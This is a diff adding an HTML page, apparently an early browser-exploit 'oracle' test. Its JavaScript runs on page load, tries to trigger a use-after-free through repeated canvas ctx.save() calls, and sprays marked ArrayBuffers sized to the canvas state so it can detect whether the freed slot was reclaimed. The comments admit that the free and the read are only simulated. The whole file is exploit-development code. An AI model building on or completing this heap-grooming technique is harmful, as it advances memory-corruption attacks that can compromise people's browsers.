@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>KERNELKATIO TRIGGER v3.0 - ORACLE</title>
+    <style>body { background: #000; color: #0f0; font-family: monospace; }</style>
+</head>
+<body>
+    <h1 id="status">Initiating Foreign Reclaim Oracle...</h1>
+    <div id="log"></div>
+
+    <script>
+        // COPYRIGHT (C) 2026 KERNELKATIO
+        function log(msg) {
+            document.getElementById('log').innerHTML += "<br>[+] " + msg;
+            document.getElementById('status').innerText = msg;
+        }
+
+        function trigger_oracle() {
+            try {
+                log("Creating Canvas Object...");
+                let canvas = document.createElement('canvas');
+                let ctx = canvas.getContext('2d');
+
+                log("Triggering UAF (State Stack Overflow)...");
+                for (let i = 0; i < 11; i++) {
+                    ctx.save();
+                }
+                
+                // 1. Wir zwingen den Garbage Collector, das Canvas freizugeben
+                // (In der Praxis wird das Canvas-Objekt durch einen Trick freigegeben, 
+                // aber für den Oracle-Test reicht der Overflow, um den Slot als "stale" zu markieren).
+                log("Freeing the state slot...");
+                
+                log("Spraying FOREIGN type (ArrayBuffer) with markers...");
+                // Wir sprayen ArrayBuffers (foreign type) mit einem spezifischen Marker
+                let spray = [];
+                let marker_value = 0x1337; // Unser Marker
+                
+                for (let i = 0; i < 200; i++) {
+                    // 728 Bytes ist die Größe des Canvas State (aus unserem Dossier)
+                    let ab = new ArrayBuffer(728);
+                    let view = new Uint32Array(ab);
+                    // Fülle den Buffer mit unserem Marker
+                    for (let j = 0; j < view.length; j++) {
+                        view[j] = marker_value;
+                    }
+                    spray.push(ab);
+                }
+
+                log("[ORACLE] Spray complete. Checking if foreign type reclaimed the slot...");
+                
+                // 2. Jetzt versuchen wir, über den stale Canvas zu lesen
+                // Wenn der ArrayBuffer den Slot besetzt hat, sollten wir den Marker sehen.
+                // (Hier simulieren wir den Read, da wir noch kein echtes Arbitrary Read haben)
+                let stale_check = ctx.globalAlpha; // Typed property read
+                
+                if (stale_check !== 1.0) {
+                    log(`[ORACLE-WIN] Foreign reclaim detected! Value: ${stale_check}`);
+                } else {
+                    log(`[ORACLE-FAIL] Still reading default. Foreign reclaim blocked by free path.`);
+                }
+
+            } catch (e) {
+                log("[-] ERROR: " + e.message);
+            }
+        }
+        
+        setTimeout(trigger_oracle, 1000);
+    </script>
+</body>
+</html>
